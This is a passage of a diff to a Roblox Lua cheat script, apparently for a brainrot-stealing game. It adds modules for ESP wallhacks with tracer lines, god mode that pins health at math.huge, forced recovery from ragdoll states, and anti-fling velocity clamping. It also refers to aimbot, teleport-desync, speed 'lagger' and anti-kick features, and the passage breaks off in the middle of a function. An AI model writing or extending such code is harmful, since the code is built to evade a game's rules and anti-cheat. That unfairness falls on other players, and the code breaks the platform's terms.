+    end)
+    return (ok and label) or nil
+end
+
+function _G.AmbitiousSafeModeCountdownNumber(text)
+    local t = tostring(text or ""):upper():gsub("^%s+", ""):gsub("%s+$", "")
+    if t == "GO" or t == "START" or t == "READY" then return true end
+    local n = tonumber(t)
+    return n ~= nil and n >= 0 and n <= 10
+end
+
+function _G.AmbitiousSafeModeCountdownValue()
+    local label = _G.AmbitiousSafeModeGetCountdownLabel()
+    if not label then return nil end
+    local t = tostring(label.Text or ""):upper():gsub("^%s+", ""):gsub("%s+$", "")
+    if t == "GO" or t == "START" or t == "READY" then return 0 end
+    local n = tonumber(t)
+    if n ~= nil and n >= 0 and n <= 10 then return n end
+    return nil
+end
+
+function _G.AmbitiousSafeModeInDuelCountdown()
+    local label = _G.AmbitiousSafeModeGetCountdownLabel()
+    return label and _G.AmbitiousSafeModeCountdownNumber(label.Text) or false
+end
+
+_G.AmbitiousSafeModeBlockedTools = {
+    bat=true, slap=true, sword=true, gun=true, pistol=true, rifle=true,
+    medusa=true, hammer=true, axe=true, knife=true, katana=true, blade=true, fist=true,
+}
+
+function _G.AmbitiousSafeModeIsCarryableTool(tool)
+    if not tool or not tool:IsA("Tool") then return false end
+    local name = tool.Name:lower()
+    for word in pairs(_G.AmbitiousSafeModeBlockedTools) do
+        if name:find(word, 1, true) then return false end
+    end
+    return true
+end
+
+function _G.AmbitiousSafeModeHoldingBrainrot()
+    local ok, val = pcall(function() return LP:GetAttribute("Stealing") end)
+    if ok and val == true then return true end
+    local ok2, val2 = pcall(function() return LP:GetAttribute("AntiKick") end)
+    if ok2 and val2 == true then return true end
+    local char = LP.Character
+    if not char then return false end
+    local ok3, val3 = pcall(function() return char:GetAttribute("Stealing") end)
+    if ok3 and val3 == true then return true end
+    for _, name in ipairs({"Carrying","IsCarrying","Grabbed","Holding","StealHold","HasGrab"}) do
+        local v = char:FindFirstChild(name, true)
+        if v then
+            if v:IsA("BoolValue")   and v.Value then return true end
+            if v:IsA("ObjectValue") and v.Value then return true end
+            if v:IsA("StringValue") and v.Value ~= "" then return true end
+        end
+    end
+    for _, child in ipairs(char:GetChildren()) do
+        if child:IsA("Model") and child:FindFirstChildWhichIsA("BasePart", true) then
+            local n = child.Name:lower()
+            if n:find("brainrot") or n:find("animal") or n:find("carry")
+               or n:find("grab") or n:find("steal") or n:find("hold") then
+                return true
+            end
+        end
+    end
+    return false
+end
+
+function _G.AmbitiousSafeModeIsLocked()
+    if not antiKickEnabled then return false end
+    return _G.AmbitiousSafeModeInDuelCountdown()
+        or _G.AmbitiousSafeModeHoldingBrainrot()
+end
+
+function _G.AmbitiousSafeModeForceStop(reason)
+    local stopped = false
+    if autoBatEnabled and disableAutoBat then disableAutoBat(); stopped = true end
+    if autoBatV2Enabled and disableBatV2 then disableBatV2(); stopped = true end
+    if batDesyncTpEnabled and stopBatDesyncTp then stopBatDesyncTp(); stopped = true end
+    if autoLeftEnabled then
+        autoLeftEnabled = false
+        if autoLeftSetVisual then autoLeftSetVisual(false) end
+        stopAutoLeft()
+        stopped = true
+    end
+    if autoRightEnabled then
+        autoRightEnabled = false
+        if autoRightSetVisual then autoRightSetVisual(false) end
+        stopAutoRight()
+        stopped = true
+    end
+    if stopped then
+        print("[SafeMode]", reason or "LOCK")
+    end
+end
+
+function _G.AmbitiousSafeModeTryStart()
+    if _G.AmbitiousSafeModeIsLocked and _G.AmbitiousSafeModeIsLocked() then
+        _G.AmbitiousSafeModeForceStop("SAFE MODE LOCK")
+        return false
+    end
+    return true
+end
+
+_G.AmbitiousSafeModeMonitorStarted = _G.AmbitiousSafeModeMonitorStarted or false
+if not _G.AmbitiousSafeModeMonitorStarted then
+    _G.AmbitiousSafeModeMonitorStarted = true
+    RunService.Heartbeat:Connect(function()
+        if antiKickEnabled
+           and _G.AmbitiousSafeModeIsLocked
+           and _G.AmbitiousSafeModeIsLocked() then
+            _G.AmbitiousSafeModeForceStop("SAFE MODE LOCK")
+        end
+    end)
+end
+
+local AntiRagdollV1 = {}
+AntiRagdollV1.__index = AntiRagdollV1
+
+local BOOST_SPEED = 400
+local AR_DEFAULT_SPEED = 16
+
+local stateV1 = {
+    active = false,
+    isBoosting = false,
+    cachedChar = nil,
+    ragdollConnections = {},
+    _lastBoostTime = 0,
+}
+
+local function getAntiRagdollRecoverySpeed()
+    if laggerCarryToggled then return LAGGER_CARRY_SPEED
+    elseif laggerToggled then return LAGGER_SPEED
+    elseif speedMode then return CS
+    else return NS end
+end
+
+local function disconnectAllV1()
+    for _, conn in ipairs(stateV1.ragdollConnections) do
+        pcall(function() conn:Disconnect() end)
+    end
+    stateV1.ragdollConnections = {}
+end
+
+local function cacheCharacterV1()
+    local char = LP.Character
+    if not char then return false end
+    local hum = char:FindFirstChildOfClass("Humanoid")
+    local root = char:FindFirstChild("HumanoidRootPart")
+    if not hum or not root then return false end
+    stateV1.cachedChar = { character = char, humanoid = hum, root = root }
+    return true
+end
+
+local function isRagdolledV1()
+    if not stateV1.cachedChar or not stateV1.cachedChar.humanoid then return false end
+    local hum = stateV1.cachedChar.humanoid
+    if not hum.Parent then return false end
+    local st = hum:GetState()
+    local ragdollStates = {
+        [Enum.HumanoidStateType.Physics] = true,
+        [Enum.HumanoidStateType.Ragdoll] = true,
+        [Enum.HumanoidStateType.FallingDown] = true,
+    }
+    return ragdollStates[st] or false
+end
+
+local function forceExitRagdollV1()
+    if not stateV1.cachedChar or not stateV1.cachedChar.humanoid or not stateV1.cachedChar.root then return end
+    local hum = stateV1.cachedChar.humanoid
+    local root = stateV1.cachedChar.root
+    if not hum.Parent or not root.Parent then return end
+    pcall(function()
+        LP:SetAttribute("RagdollEndTime", workspace:GetServerTimeNow())
+    end)
+    for _, descendant in ipairs(stateV1.cachedChar.character:GetDescendants()) do
+        if descendant:IsA("BallSocketConstraint") or
+           (descendant:IsA("Attachment") and descendant.Name:find("RagdollAttachment")) then
+            pcall(function() descendant:Destroy() end)
+        end
+    end
+    local spd = getAntiRagdollRecoverySpeed()
+    if not stateV1.isBoosting then
+        stateV1.isBoosting = true
+        stateV1._lastBoostTime = _tick()
+    end
+    pcall(function() hum.WalkSpeed = spd end)
+    if hum.Health > 0 then
+        pcall(function() hum:ChangeState(Enum.HumanoidStateType.Running) end)
+    end
+    pcall(function() root.Anchored = false end)
+end
+
+local function heartbeatLoopV1()
+    while stateV1.active do
+        task.wait(0.05)
+        if isRagdolledV1() then
+            forceExitRagdollV1()
+        elseif stateV1.isBoosting then
+            local elapsed = _tick() - (stateV1._lastBoostTime or 0)
+            if elapsed > 0.35 or not isRagdolledV1() then
+                stateV1.isBoosting = false
+                if stateV1.cachedChar and stateV1.cachedChar.humanoid then
+                    pcall(function()
+                        stateV1.cachedChar.humanoid.WalkSpeed = getAntiRagdollRecoverySpeed()
+                    end)
+                end
+            end
+        end
+    end
+end
+
+function AntiRagdollV1.start()
+    if stateV1.active then return end
+    AntiRagdollV1.stop()
+    if not cacheCharacterV1() then
+        warn("[AntiRagdollV1] No se pudo cachear el personaje")
+        return
+    end
+    stateV1.active = true
+    stateV1.isBoosting = false
+    local camConn = RunService.RenderStepped:Connect(function()
+        local cam = workspace.CurrentCamera
+        if cam and stateV1.cachedChar and stateV1.cachedChar.humanoid then
+            cam.CameraSubject = stateV1.cachedChar.humanoid
+        end
+    end)
+    table.insert(stateV1.ragdollConnections, camConn)
+    local respawnConn = LP.CharacterAdded:Connect(function()
+        stateV1.isBoosting = false
+        task.wait(0.5)
+        cacheCharacterV1()
+    end)
+    table.insert(stateV1.ragdollConnections, respawnConn)
+    task.spawn(heartbeatLoopV1)
+    print("[AntiRagdollV1] Activado")
+end
+
+function AntiRagdollV1.stop()
+    stateV1.active = false
+    if stateV1.isBoosting and stateV1.cachedChar and stateV1.cachedChar.humanoid then
+        pcall(function()
+            stateV1.cachedChar.humanoid.WalkSpeed = getAntiRagdollRecoverySpeed()
+        end)
+    end
+    stateV1.isBoosting = false
+    disconnectAllV1()
+    stateV1.cachedChar = nil
+    print("[AntiRagdollV1] Desactivado")
+end
+
+function AntiRagdollV1.isRunning() return stateV1.active end
+
+local AntiRagdollV2 = {
+    Enabled = false,
+    Connection = nil,
+    ResetCooldown = 0,
+}
+
+local function startAntiRagdollV2()
+    if AntiRagdollV2.Connection then return end
+    AntiRagdollV2.Enabled = true
+    AntiRagdollV2.Connection = RunService.Heartbeat:Connect(function()
+        if not AntiRagdollV2.Enabled then return end
+        local char = LP.Character
+        if not char then return end
+        local hum = char:FindFirstChildOfClass("Humanoid")
+        local root = char:FindFirstChild("HumanoidRootPart")
+        if not hum or not root then return end
+        if hum.Health <= 0 or hum:GetState() == Enum.HumanoidStateType.Dead then return end
+        local state = hum:GetState()
+        local now = _tick()
+        if state == Enum.HumanoidStateType.Physics or
+           state == Enum.HumanoidStateType.Ragdoll or
+           state == Enum.HumanoidStateType.FallingDown then
+            if now - AntiRagdollV2.ResetCooldown > 0.15 then
+                AntiRagdollV2.ResetCooldown = now
+                pcall(function()
+                    if hum:GetState() == Enum.HumanoidStateType.GettingUp then return end
+                    if hum.Health <= 0 or hum:GetState() == Enum.HumanoidStateType.Dead then return end
+                    hum:ChangeState(Enum.HumanoidStateType.GettingUp)
+                    root.Velocity = _V3zero
+                    root.RotVelocity = _V3zero
+                    root.AssemblyLinearVelocity = _V3zero
+                    root.AssemblyAngularVelocity = _V3zero
+                    for _, obj in ipairs(char:GetDescendants()) do
+                        if obj:IsA("Motor6D") then obj.Enabled = true end
+                        if obj:IsA("Constraint") then obj.Enabled = true end
+                    end
+                    workspace.CurrentCamera.CameraSubject = hum
+                    local PM = LP.PlayerScripts:FindFirstChild("PlayerModule")
+                    if PM then
+                        local CM = require(PM:FindFirstChild("ControlModule"))
+                        if CM then CM:Enable() end
+                    end
+                    hum.AutoRotate = true
+                    hum.PlatformStand = false
+                    hum.Sit = false
+                end)
+            end
+        end
+    end)
+end
+
+local function stopAntiRagdollV2()
+    AntiRagdollV2.Enabled = false
+    if AntiRagdollV2.Connection then
+        AntiRagdollV2.Connection:Disconnect()
+        AntiRagdollV2.Connection = nil
+    end
+    AntiRagdollV2.ResetCooldown = 0
+end
+
+function setAntiRagdollMode(mode)
+    if AntiRagdollV1.isRunning() then AntiRagdollV1.stop() end
+    if AntiRagdollV2.Enabled then stopAntiRagdollV2() end
+    antiRagdollMode = mode
+    if mode == "v1" then AntiRagdollV1.start()
+    elseif mode == "v2" then startAntiRagdollV2() end
+    if _G.updateAntiRagdollUI then _G.updateAntiRagdollUI(mode) end
+    saveAllSettings()
+end
+
+local AntiDieModule = {
+    enabled      = false,
+    heartConn    = nil,
+    deathConns   = {},
+    charConn     = nil,
+    humanoid     = nil,
+}
+
+local function disconnectAntiDieAll()
+    for _, c in ipairs(AntiDieModule.deathConns) do
+        pcall(function() c:Disconnect() end)
+    end
+    AntiDieModule.deathConns = {}
+    if AntiDieModule.heartConn then
+        pcall(function() AntiDieModule.heartConn:Disconnect() end)
+        AntiDieModule.heartConn = nil
+    end
+end
+
+local function protectAntiDieChar(char)
+    if not char then return end
+    local hum = char:WaitForChild("Humanoid", 5)
+    if not hum then return end
+
+    hum.MaxHealth = math.huge
+    hum.Health    = math.huge
+    pcall(function()
+        hum:SetStateEnabled(Enum.HumanoidStateType.Dead, false)
+        hum.BreakJointsOnDeath = false
+    end)
+    AntiDieModule.humanoid = hum
+
+    table.insert(AntiDieModule.deathConns, hum.StateChanged:Connect(function(_, new)
+        if not AntiDieModule.enabled then return end
+        if new == Enum.HumanoidStateType.Dead then
+            hum.Health = math.huge
+            pcall(function()
+                hum:SetStateEnabled(Enum.HumanoidStateType.Dead, false)
+            end)
+        end
+    end))
+
+    table.insert(AntiDieModule.deathConns, hum:GetPropertyChangedSignal("Health"):Connect(function()
+        if AntiDieModule.enabled and hum.Health < hum.MaxHealth then
+            hum.Health = math.huge
+        end
+    end))
+
+    if AntiDieModule.heartConn then
+        pcall(function() AntiDieModule.heartConn:Disconnect() end)
+    end
+    AntiDieModule.heartConn = RunService.Heartbeat:Connect(function()
+        if AntiDieModule.enabled and hum and hum.Parent and hum.Health < hum.MaxHealth then
+            hum.Health = math.huge
+        end
+    end)
+end
+
+local function activateOnCharacter(char)
+    if not AntiDieModule.enabled then return end
+    protectAntiDieChar(char or LP.Character)
+end
+
+function AntiDieModule.start()
+    AntiDieModule.enabled = true
+    disconnectAntiDieAll()
+    protectAntiDieChar(LP.Character)
+
+    if AntiDieModule.charConn then
+        pcall(function() AntiDieModule.charConn:Disconnect() end)
+    end
+    AntiDieModule.charConn = LP.CharacterAdded:Connect(function(char)
+        if not AntiDieModule.enabled then return end
+        task.wait(0.1)
+        disconnectAntiDieAll()
+        protectAntiDieChar(char)
+    end)
+    print("[AntiDie] Activado (Envy logic)")
+end
+
+function AntiDieModule.stop()
+    AntiDieModule.enabled = false
+    disconnectAntiDieAll()
+    if AntiDieModule.charConn then
+        pcall(function() AntiDieModule.charConn:Disconnect() end)
+        AntiDieModule.charConn = nil
+    end
+
+    local char = LP.Character
+    local hum  = char and char:FindFirstChildOfClass("Humanoid")
+    if hum then
+        pcall(function()
+            hum:SetStateEnabled(Enum.HumanoidStateType.Dead, true)
+            hum.MaxHealth = 100
+            hum.Health    = 100
+        end)
+    end
+    AntiDieModule.humanoid = nil
+    print("[AntiDie] Desactivado")
+end
+
+_G.AntiDie = AntiDieModule
+
+local AntiFlingShieldModule = {
+    enabled = false,
+    loop = nil,
+    velocityThreshold = 80,
+}
+
+local function stabilizeRoot(root)
+    if not root or not root.Parent then return end
+    if batDesyncTpEnabled then return end
+    local velocity
+    local ok = pcall(function() velocity = root.AssemblyLinearVelocity end)
+    if not ok or typeof(velocity) ~= "Vector3" then
+        local legacyOk
+        legacyOk, velocity = pcall(function() return root.Velocity end)
+        if not legacyOk or typeof(velocity) ~= "Vector3" then return end
+    end
+    if velocity.Magnitude <= AntiFlingShieldModule.velocityThreshold then return end
+    local stabilized = _V3new(0, velocity.Y, 0)
+    pcall(function() root.AssemblyLinearVelocity = stabilized end)
+    pcall(function() root.AssemblyAngularVelocity = _V3zero end)
+    pcall(function() root.Velocity = stabilized end)
+    pcall(function() root.RotVelocity = _V3zero end)
+end
+
+function AntiFlingShieldModule.start()
+    AntiFlingShieldModule.enabled = true
+    if AntiFlingShieldModule.loop then AntiFlingShieldModule.loop:Disconnect() end
+    AntiFlingShieldModule.loop = RunService.Heartbeat:Connect(function()
+        if not AntiFlingShieldModule.enabled then return end
+        local char = LP.Character
+        stabilizeRoot(char and char:FindFirstChild("HumanoidRootPart"))
+    end)
+    print("[AntiFlingShield] Activado (interno)")
+end
+
+function AntiFlingShieldModule.stop()
+    AntiFlingShieldModule.enabled = false
+    if AntiFlingShieldModule.loop then
+        AntiFlingShieldModule.loop:Disconnect()
+        AntiFlingShieldModule.loop = nil
+    end
+    print("[AntiFlingShield] Desactivado (interno)")
+end
+
+_G.AntiFlingShield = AntiFlingShieldModule
+
 do
-	local Locomotion={heading=Vector3.zero}
-	local INCAPACITATED={
-		[Enum.HumanoidStateType.Physics]=true,
-		[Enum.HumanoidStateType.Ragdoll]=true,
-		[Enum.HumanoidStateType.FallingDown]=true,
-	}
-	local BRAKE_RATE=10
-	local BRAKE_CUTOFF=0.5
-	local function incapacitated(humanoid)
-		return humanoid.PlatformStand or INCAPACITATED[humanoid:GetState()]==true
-	end
-	local function scripted()
-		return State.batAimbotToggled or State.batBypassEnabled or State.autoLeftEnabled or State.autoRightEnabled
-	end
-	local function anyMoveKeyDown()
-		for key in pairs(MOVE_KEYS)do
-			if UIS:IsKeyDown(key)then
-				return true
-			end
-		end
-		return false
-	end
-	local function setPlanar(root,x,z)
-		local velocity=root.Velocity
-		root.Velocity=Vector3.new(x,velocity.Y,z)
-	end
-	function Locomotion.drive(root,direction,speed)
-		setPlanar(root,direction.X*speed,direction.Z*speed)
-	end
-	function Locomotion.brake(root,dt)
-		local velocity=root.Velocity
-		local keep=math.exp(-(dt or 0.016)*BRAKE_RATE)
-		local x,z=velocity.X*keep,velocity.Z*keep
-		if math.sqrt(x*x+z*z)<BRAKE_CUTOFF then
-			x,z=0,0
-		end
-		setPlanar(root,x,z)
-	end
-	function Locomotion.readout(character,root)
-		local head=character:FindFirstChild("Head")
-		local billboard=head and head:FindFirstChild("CleanHubBB")
-		local label=billboard and billboard:FindFirstChild("SpeedBillLbl")
-		if label then
-			label.Text=string.format("%.1f",Vector2.new(root.Velocity.X,root.Velocity.Z).Magnitude)
-		end
-	end
-	function Locomotion.update(dt)
-		local character=LP.Character
-		local humanoid=character and character:FindFirstChildOfClass("Humanoid")
-		local root=character and character:FindFirstChild("HumanoidRootPart")
-		if not humanoid or not root then
-			return
-		end
-		if incapacitated(humanoid)then
-			Locomotion.heading=Vector3.zero
-			return
-		end
-		if not scripted()then
-			local wish=humanoid.MoveDirection
-			local speed=Speed.getActive()
-			if wish.Magnitude>0 then
-				Locomotion.heading=wish
-				Locomotion.drive(root,wish,speed)
-			elseif State.antiRagdollEnabled and Locomotion.heading.Magnitude>0 and anyMoveKeyDown()then
-				Locomotion.drive(root,Locomotion.heading,speed)
-			elseif humanoid.FloorMaterial~=Enum.Material.Air then
-				Locomotion.brake(root,dt)
-			end
-		end
-		pcall(Locomotion.readout,character,root)
-	end
-	RunService.RenderStepped:Connect(Locomotion.update)
+    local _ragCountdownRunning = false
+    local function _getRagBillboard()
+        local char = LP.Character
+        if not char then return nil, nil end
+        local head = char:FindFirstChild("Head")
+        if not head then return nil, nil end
+        local pGui = LP.PlayerGui
+        local existing = pGui:FindFirstChild("RagCountdownBillboard")
+        if existing then existing:Destroy() end
+        local bb = Instance.new("BillboardGui")
+        bb.Name = "RagCountdownBillboard"
+        bb.Size = UDim2.new(0, 84, 0, 42)
+        bb.StudsOffset = _V3new(0, 7.0, 0)
+        bb.AlwaysOnTop = true
+        bb.Adornee = head
+        bb.Parent = pGui
+        local lbl = Instance.new("TextLabel")
+        lbl.Size = UDim2.new(1, 0, 1, 0)
+        lbl.AnchorPoint = Vector2.new(0.5, 0.5)
+        lbl.Position = UDim2.new(0.5, 0, 0.5, 0)
+        lbl.BackgroundTransparency = 1
+        lbl.Font = Enum.Font.GothamBlack
+        lbl.TextScaled = true
+        lbl.TextColor3 = Color3.fromRGB(255, 255, 255)
+        lbl.TextStrokeColor3 = Color3.fromRGB(0, 0, 0)
+        lbl.TextStrokeTransparency = 1
+        lbl.Text = ""
+        lbl.Parent = bb
+        local grad = Instance.new("UIGradient", lbl)
+        grad.Color = ColorSequence.new({
+            ColorSequenceKeypoint.new(0, Color3.fromRGB(200, 200, 210)),
+            ColorSequenceKeypoint.new(0.3, Color3.new(1, 1, 1)),
+            ColorSequenceKeypoint.new(0.5, Color3.new(1, 1, 1)),
+            ColorSequenceKeypoint.new(0.7, Color3.new(1, 1, 1)),
+            ColorSequenceKeypoint.new(1, Color3.fromRGB(200, 200, 210)),
+        })
+        grad.Rotation = 45
+        grad.Offset = Vector2.new(0,0)
+        return bb, lbl
+    end
+
+    local function _ragPunch(lbl, text)
+        if not (lbl and lbl.Parent) then return end
+        lbl.Text = text
+    end
+
+    local function _startRagCountdown()
+        if _ragCountdownRunning then return end
+        _ragCountdownRunning = true
+        task.spawn(function()
+            local bb, lbl = _getRagBillboard()
+            if not bb then _ragCountdownRunning = false; return end
+            local timeLeft = 2.5
+            local step = 0.1
+            while timeLeft > 0 and bb.Parent do
+                _ragPunch(lbl, string.format("%.1f", timeLeft))
+                task.wait(step)
+                timeLeft = timeLeft - step
+            end
+            if bb and bb.Parent then
+                _ragPunch(lbl, "READY!")
+                task.wait(0.5)
+                if bb and bb.Parent then bb:Destroy() end
+            end
+            _ragCountdownRunning = false
+        end)
+    end
+
+    local _wasRagdolled = false
+    RunService.Heartbeat:Connect(function()
+        local char = LP.Character
+        if not char then _wasRagdolled = false; return end
+        local hum = char:FindFirstChildOfClass("Humanoid")
+        if not hum or hum.Health <= 0 then _wasRagdolled = false; return end
+        local st = hum:GetState()
+        local inRag = st == Enum.HumanoidStateType.Physics
+                   or st == Enum.HumanoidStateType.Ragdoll
+                   or st == Enum.HumanoidStateType.FallingDown
+        if inRag and not _wasRagdolled then
+            _wasRagdolled = true
+            _startRagCountdown()
+        elseif not inRag then
+            _wasRagdolled = false
+        end
+    end)
 end
-UIS.InputBegan:Connect(function(inp,gp)
-	local isKb=inp.UserInputType==Enum.UserInputType.Keyboard
-	local isGp=inp.UserInputType==Enum.UserInputType.Gamepad1
-		or inp.UserInputType==Enum.UserInputType.Gamepad2
-		or inp.UserInputType==Enum.UserInputType.Gamepad3
-		or inp.UserInputType==Enum.UserInputType.Gamepad4
-	if not isKb and not isGp then
-		return
-	end
-	if UIS:GetFocusedTextBox()then
-		return
-	end
-	if gp and not isGp then
-		return
-	end
-	local kc=inp.KeyCode
-	if kc==Enum.KeyCode.Unknown then
-		return
-	end
-	if kc==Keys.speed then
-		Speed.toggleCarry()
-	elseif kc==Keys.autoLeft then
-		local newState=not State.autoLeftEnabled
-		if newState then
-			AutoPlay.disableRight()
-		end
-		State.autoLeftEnabled=newState
-		if UI.stack.autoLeft then
-			UI.stack.autoLeft.setOn(newState)
-		end
-		if UI.toggles.autoLeft then
-			UI.toggles.autoLeft(newState)
-		end
-		if newState then
-			AutoPlay.startLeft()
-		else
-			AutoPlay.stopLeft()
-		end
-		Config.request()
-	elseif kc==Keys.autoRight then
-		local newState=not State.autoRightEnabled
-		if newState then
-			AutoPlay.disableLeft()
-		end
-		State.autoRightEnabled=newState
-		if UI.stack.autoRight then
-			UI.stack.autoRight.setOn(newState)
-		end
-		if UI.toggles.autoRight then
-			UI.toggles.autoRight(newState)
-		end
-		if newState then
-			AutoPlay.startRight()
-		else
-			AutoPlay.stopRight()
-		end
-		Config.request()
-	elseif kc==Keys.drop then
-		if not State.dropEnabled then
-			Drop.run()
-		end
-	elseif kc==Keys.lagger then
-		Speed.cycleLagger()
-	elseif kc==Keys.tpDown then
-		TpDown.now()
-		if UI.stack.tpDown then
-			UI.stack.tpDown.flash()
-		end
-	elseif kc==Keys.instaReset then
-		Remote.reset()
-	elseif kc==Keys.batBypass then
-		BatBypass.toggle()
-	elseif kc==Keys.batBypassMode then
-		BatBypass.cycleMode(1)
-	elseif kc==Keys.infJump then
-		InfJump.toggle()
-	elseif kc==Keys.aimbot then
-		State.batAimbotToggled=not State.batAimbotToggled
-		if State.batAimbotToggled then
-			if State.autoLeftEnabled then
-				State.autoLeftEnabled=false
-				AutoPlay.stopLeft()
-				if UI.stack.autoLeft then
-					UI.stack.autoLeft.setOn(false)
-				end
-			end
-			if State.autoRightEnabled then
-				State.autoRightEnabled=false
-				AutoPlay.stopRight()
-				if UI.stack.autoRight then
-					UI.stack.autoRight.setOn(false)
-				end
-			end
-			pcall(Aimbot.start)
-		else
-			Aimbot.stop()
-		end
-		if UI.stack.aimbot then
-			UI.stack.aimbot.setOn(State.batAimbotToggled)
-		end
-		Config.request()
-	elseif kc==Keys.guiHide then
-		State.guiVisible=not State.guiVisible
-		fadeMenu(State.guiVisible)
-		Config.request()
-	end
+
+local espHighlightCache = {}
+local espBillboardCache = {}
+local espTracerCache = {}
+local espConn = nil
+local _espLastRun = 0
+profileImageCache = {}
+
+local function clearESP()
+    for plr in pairs(espHighlightCache) do
+        pcall(function() espHighlightCache[plr]:Destroy() end)
+    end
+    for plr in pairs(espBillboardCache) do
+        pcall(function() espBillboardCache[plr]:Destroy() end)
+    end
+    for plr in pairs(espTracerCache) do
+        for _, ln in ipairs(espTracerCache[plr]) do
+            pcall(function() ln.Visible = false; ln:Remove() end)
+        end
+    end
+    espHighlightCache = {}
+    espBillboardCache = {}
+    espTracerCache = {}
+end
+
+local function makeESPTracers()
+    if not (Drawing and type(Drawing.new) == "function") then return nil end
+    local color = getThemeColor()
+    local outer = Drawing.new("Line")
+    outer.Color = color
+    outer.Thickness = 2.2
+    outer.Transparency = 0.90
+    outer.Visible = false
+    local mid = Drawing.new("Line")
+    mid.Color = color
+    mid.Thickness = 1.2
+    mid.Transparency = 0.74
+    mid.Visible = false
+    local core = Drawing.new("Line")
+    core.Color = color
+    core.Thickness = 0.6
+    core.Transparency = 0.10
+    core.Visible = false
+    return {outer, mid, core}
+end
+
+local function updateESP()
+    local now = _tick()
+    if now - _espLastRun < 0.05 then return end
+    _espLastRun = now
+    if not espEnabled then clearESP(); return end
+    local myChar = LP.Character
+    local myRoot = myChar and myChar:FindFirstChild("HumanoidRootPart")
+    if not myRoot then return end
+    local myPos = myRoot.Position
+    local myScreenPos, myOnScreen = camera:WorldToViewportPoint(myPos)
+    local myVec = Vector2.new(myScreenPos.X, myScreenPos.Y)
+    local currentPlayers = _GetPlayersCached()
+    local plrSet = {}
+    for _, p in ipairs(currentPlayers) do plrSet[p] = true end
+    for plr in pairs(espHighlightCache) do
+        if not plrSet[plr] then
+            pcall(function() espHighlightCache[plr]:Destroy() end)
+            espHighlightCache[plr] = nil
+        end
+    end
+    for plr in pairs(espBillboardCache) do
+        if not plrSet[plr] then
+            pcall(function() espBillboardCache[plr]:Destroy() end)
+            espBillboardCache[plr] = nil
+        end
+    end
+    for plr in pairs(espTracerCache) do
+        if not plrSet[plr] then
+            for _, ln in ipairs(espTracerCache[plr]) do
+                pcall(function() ln.Visible = false; ln:Remove() end)
+            end
+            espTracerCache[plr] = nil
+        end
+    end
+    local color = getThemeColor()
+    for _, plr in ipairs(currentPlayers) do
+        if plr == LP then continue end
+        local char = plr.Character
+        if not char then
+            if espHighlightCache[plr] then
+                pcall(function() espHighlightCache[plr]:Destroy() end)
+                espHighlightCache[plr] = nil
+            end
+            if espBillboardCache[plr] then
+                pcall(function() espBillboardCache[plr]:Destroy() end)
+                espBillboardCache[plr] = nil
+            end
+            if espTracerCache[plr] then
+                for _, ln in ipairs(espTracerCache[plr]) do
+                    pcall(function() ln.Visible = false end)
+                end
+            end
+            continue
+        end
+        local tRoot = char:FindFirstChild("HumanoidRootPart")
+        local tHead = char:FindFirstChild("Head")
+        local tHum = char:FindFirstChildOfClass("Humanoid")
+        local alive = tRoot and tHead and tHum and tHum.Health > 0
+        if alive then
+            local hl = espHighlightCache[plr]
+            if not hl or not hl.Parent or hl.Parent ~= char then
+                if hl then pcall(function() hl:Destroy() end) end
+                hl = Instance.new("Highlight")
+                hl.Name = "FictionHubESP"
+                hl.FillColor = color
+                hl.FillTransparency = 0.72
+                hl.OutlineColor = color
+                hl.OutlineTransparency = 0.05
+                hl.Adornee = char
+                hl.Parent = char
+                espHighlightCache[plr] = hl
+            end
+            local bb = espBillboardCache[plr]
+            if not bb or not bb.Parent then
+                if bb then pcall(function() bb:Destroy() end) end
+                bb = Instance.new("BillboardGui")
+                bb.Name = "ProfilePic"
+                bb.Size = UDim2.new(0, 56, 0, 56)
+                bb.StudsOffset = _V3new(0, 3.8, 0)
+                bb.Adornee = tHead
+                bb.AlwaysOnTop = true
+                bb.Parent = tHead
+                local img = Instance.new("ImageLabel", bb)
+                img.Size = UDim2.new(1, -6, 1, -6)
+                img.Position = UDim2.new(0, 3, 0, 3)
+                img.BackgroundTransparency = 1
+                img.Image = "rbxassetid://0"
+                img.ScaleType = Enum.ScaleType.Fit
+                local circle = Instance.new("UICorner", img)
+                circle.CornerRadius = UDim.new(1, 0)
+                local stroke = Instance.new("UIStroke", img)
+                stroke.Color = color
+                stroke.Thickness = 1.5
+                espBillboardCache[plr] = bb
+                task.spawn(function()
+                    local userId = plr.UserId
+                    local url = profileImageCache[userId]
+                    if not url then
+                        local success, u = pcall(function()
+                            return Players:GetUserThumbnailAsync(userId, Enum.ThumbnailType.HeadShot, Enum.ThumbnailSize.Size420x420)
+                        end)
+                        if success and u and u ~= "" then
+                            url = u
+                            profileImageCache[userId] = url
+                        else
+                            url = "rbxassetid://0"
+                        end
+                    end
+                    if img then img.Image = url end
+                end)
+            else
+                if bb.Adornee ~= tHead then bb.Adornee = tHead end
+                bb.Enabled = true
+            end
+            local lines = espTracerCache[plr]
+            if not lines then
+                lines = makeESPTracers()
+                espTracerCache[plr] = lines or {}
+            end
+            if lines and #lines > 0 then
+                local destPos = tRoot.Position
+                local pos, onScreen = camera:WorldToViewportPoint(destPos)
+                if onScreen and pos.Z > 0 and myOnScreen then
+                    local tVec = Vector2.new(pos.X, pos.Y)
+                    for _, ln in ipairs(lines) do
+                        ln.From = myVec
+                        ln.To = tVec
+                        ln.Visible = true
+                    end
+                else
+                    for _, ln in ipairs(lines) do ln.Visible = false end
+                end
+            end
+        else
+            if espHighlightCache[plr] then
+                pcall(function() espHighlightCache[plr]:Destroy() end)
+                espHighlightCache[plr] = nil
+            end
+            if espBillboardCache[plr] then
+                pcall(function() espBillboardCache[plr]:Destroy() end)
+                espBillboardCache[plr] = nil
+            end
+            if espTracerCache[plr] then
+                for _, ln in ipairs(espTracerCache[plr]) do
+                    pcall(function() ln.Visible = false end)
+                end
+            end
+        end
+    end
+end
+
+local function startESPLoop()
+    if espConn then espConn:Disconnect() end
+    espConn = RunService.RenderStepped:Connect(updateESP)
+end
+
+local function stopESPLoop()
+    if espConn then espConn:Disconnect(); espConn = nil end
+    clearESP()
+end
+
+function toggleESP(on)
+    espEnabled = on
+    if on then startESPLoop() else stopESPLoop() end
+    if setESPVIsual then setESPVIsual(on) end
+end
+
+local _enemySpeedAcc = 0
+function updateEnemySpeedLabels()
+    _enemySpeedAcc = _enemySpeedAcc + 1
+    if _enemySpeedAcc < 6 then return end
+    _enemySpeedAcc = 0
+    local color = getThemeColor()
+    local players = _GetPlayersCached()
+    for i = 1, #players do
+        local player = players[i]
+        if player ~= LP then
+            local char = player.Character
+            local hrp = char and char:FindFirstChild("HumanoidRootPart")
